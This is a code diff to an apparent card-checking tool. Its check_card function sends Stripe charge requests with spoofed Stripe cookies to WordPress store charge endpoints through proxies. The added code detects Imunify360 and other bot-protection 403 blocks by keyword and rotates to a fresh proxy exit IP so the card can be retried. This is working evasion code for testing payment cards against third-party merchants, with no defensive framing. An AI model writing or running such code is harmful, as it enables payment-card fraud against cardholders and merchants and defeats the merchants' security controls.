@@ -2,6 +2,7 @@ import os
 import random
 import string
 import time
+import uuid
 from typing import Any
 from urllib.parse import urlparse
 
@@ -115,6 +116,32 @@ async def _proxy_exit_ip(session: str | None = None) -> str | None:
         return ip[:45] or None
     except Exception:
         return None
+
+
+# WAF/bot-protection blocks (e.g. Imunify360) reject the request at the edge
+# before it reaches the WP charge handler, so the Stripe token is never
+# consumed and the card can be safely retried from a different proxy exit IP.
+_BOT_BLOCK_FRAGMENTS = (
+    "imunify360",
+    "bot-protection",
+    "bot protection",
+    "should be whitelisted",
+    "access denied",
+)
+
+
+def _is_bot_block(status_code: int, text: str) -> bool:
+    if status_code != 403:
+        return False
+    lowered = (text or "").lower()
+    return any(fragment in lowered for fragment in _BOT_BLOCK_FRAGMENTS)
+
+
+def _charge_retries() -> int:
+    raw = os.getenv("STRIPE_CHARGE_RETRIES", "").strip()
+    if raw.isdigit() and int(raw) > 0:
+        return int(raw)
+    return 3
 
 
 _CCN_ERROR_CODES = frozenset({"incorrect_cvc", "invalid_cvc"})
@@ -258,20 +285,38 @@ async def check_card(
     if not isinstance(cvc_check, str):
         cvc_check = None
 
-    proxy_ip = await _proxy_exit_ip(session)
     charge_payload = _build_charge_payload(charge_url, identity, token_id, amount)
-    charge_res = await http.post(
-        charge_url,
-        pdata=charge_payload,
-        headers=_charge_headers(charge_url),
-        cookies={
-            "stripe_mid": muid,
-            "stripe_sid": sid,
-            "__stripe_mid": muid,
-            "__stripe_sid": sid,
-        },
-        session=session,
-    )
+    charge_headers = _charge_headers(charge_url)
+    charge_cookies = {
+        "stripe_mid": muid,
+        "stripe_sid": sid,
+        "__stripe_mid": muid,
+        "__stripe_sid": sid,
+    }
+
+    # Retry WAF/bot-protection 403s on a fresh proxy exit IP (token is still
+    # unused, since the block happens before the charge handler runs).
+    max_attempts = _charge_retries() if http.proxy_enabled() else 1
+    charge_session = session
+    charge_res = None
+    proxy_ip = None
+    for attempt in range(max_attempts):
+        proxy_ip = await _proxy_exit_ip(charge_session)
+        charge_res = await http.post(
+            charge_url,
+            pdata=charge_payload,
+            headers=charge_headers,
+            cookies=charge_cookies,
+            session=charge_session,
+        )
+        if (
+            http.proxy_enabled()
+            and attempt + 1 < max_attempts
+            and _is_bot_block(charge_res.status_code, charge_res.text)
+        ):
+            charge_session = uuid.uuid4().hex[:12]
+            continue
+        break
     charge_json = None
     try:
         charge_json = charge_res.json()
